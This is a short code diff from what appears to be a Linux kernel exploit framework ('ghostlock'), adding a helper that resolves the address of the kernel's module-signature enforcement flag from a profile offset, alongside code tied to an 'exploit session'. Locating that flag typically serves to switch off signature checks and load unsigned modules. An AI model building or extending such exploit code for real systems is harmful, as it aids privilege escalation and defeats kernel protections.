@@ -14,6 +14,14 @@ namespace ghostlock::profile {
             4);
     }
 
+    /* Optional module-signature gate target (`kernel.symbols.sig_enforce`).
+     * 0 when the profile omits it (kernels without CONFIG_MODULE_SIG). */
+    inline uintptr_t sig_enforce_image() {
+        const kernel_offsets *values = ghostlock::session::g_exploit_session.profile.values();
+        if (!values || values->offsets.sig_enforce == 0) return 0;
+        return ghostlock::kernel::KIMAGE_TEXT_BASE + values->offsets.sig_enforce;
+    }
+
     inline uintptr_t slide_nfulnl_logger() {
         return ghostlock::session::g_exploit_session.addresses.data_alias(slide_nfulnl_logger_image());
     }
